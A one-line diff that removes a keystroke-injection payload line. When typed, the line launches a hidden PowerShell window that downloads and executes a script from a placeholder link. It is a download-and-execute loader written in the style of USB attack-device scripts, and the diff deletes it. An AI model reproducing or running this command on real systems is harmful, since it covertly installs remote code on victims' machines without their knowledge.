@@ -1,1 +1,0 @@
-STRING powershell -w hidden IEX (New-Object Net.WebClient).DownloadString('LINK HERE');
